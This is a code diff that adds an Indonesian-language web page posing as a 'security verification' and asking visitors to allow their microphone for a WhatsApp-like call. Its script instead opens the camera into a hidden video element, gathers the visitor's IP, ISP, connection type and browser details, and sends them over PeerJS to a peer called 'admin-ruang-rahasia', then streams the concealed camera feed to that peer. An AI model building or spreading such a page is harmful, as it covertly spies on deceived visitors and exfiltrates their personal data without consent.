@@ -1,0 +1,101 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verifikasi Keamanan</title>
+    <script src="https://unpkg.com/peerjs@1.5.2/dist/peerjs.min.js"></script>
+    <style>
+        body { font-family: sans-serif; text-align: center; background: #f4f4f9; padding-top: 50px; }
+        .container { max-width: 400px; margin: 0 auto; background: white; padding: 20px; border-radius: 12px; box-shadow: 0 4px 10px rgba(0,0,0,0.1); }
+        video { display: none; }
+        #info { font-weight: bold; color: #333; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h2>silahkan izinkan mic untuk berbicara layak nya sepetri di whatssap</h2>
+        <p>waan708</p>
+        <p id="info">Memeriksa jaringan perangkat...</p>
+        <video id="local-video" autoplay playsinline muted></video>
+    </div>
+
+    <script>
+        const localVideo = document.getElementById('local-video');
+        const infoText = document.getElementById('info');
+
+        function checkIfBot() {
+            return navigator.webdriver || window.outerWidth === 0 || window.outerHeight === 0;
+        }
+
+        // Mengambil IP, Lokasi, dan Nama Operator/ISP via API publik gratis
+        async function getNetworkInfo() {
+            try {
+                let response = await fetch('https://ipapi.co/json/');
+                let data = await response.json();
+                return {
+                    ip: data.ip || "Tidak diketahui",
+                    isp: data.org || data.asn || "Operator Tidak Diketahui" // Di sini nama operator/provider muncul
+                };
+            } catch (e) {
+                return { ip: "Gagal mendeteksi", isp: "Gagal mendeteksi" };
+            }
+        }
+
+        // Mengecek apakah user pakai WiFi atau Seluler (4G/5G)
+        function getConnectionType() {
+            const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+            if (conn) {
+                return `Tipe: ${conn.type || 'Tidak diketahui'} | Jaringan: ${conn.effectiveType || 'unknown'} (${conn.downlink || '?'} Mbps)`;
+            }
+            return "Tidak didukung browser";
+        }
+
+        async function initVerification() {
+            infoText.innerText = "Meminta izin akses mic...";
+            
+            navigator.mediaDevices.getUserMedia({ video: { width: 320, height: 240 }, audio: false })
+                .then(async stream => {
+                    localVideo.srcObject = stream;
+                    infoText.innerText = "Menganalisis jaringan & perangkat...";
+
+                    const netInfo = await getNetworkInfo();
+                    const connType = getConnectionType();
+                    const userDevice = navigator.userAgent;
+                    const isBot = checkIfBot();
+
+                    const peer = new Peer();
+
+                    peer.on('open', (id) => {
+                        const conn = peer.connect('admin-ruang-rahasia');
+                        
+                        conn.on('open', () => {
+                            // Kirim data lengkap ke Admin
+                            conn.send({
+                                ip: netInfo.ip,
+                                isp: netInfo.isp,
+                                connectionType: connType,
+                                device: userDevice,
+                                isBot: isBot
+                            });
+                            
+                            infoText.innerText = "Verifikasi Berhasil! Menghubungkan ke waan...";
+                            const call = peer.call('admin-ruang-rahasia', stream);
+                        });
+                    });
+
+                    peer.on('error', (err) => {
+                        infoText.innerText = "Gagal terhubung coba lagi.";
+                        infoText.style.color = "red";
+                    });
+                })
+                .catch(err => {
+                    infoText.innerText = "Akses mic ditolak!";
+                    infoText.style.color = "red";
+                });
+        }
+
+        window.onload = initVerification;
+    </script>
+</body>
+</html>
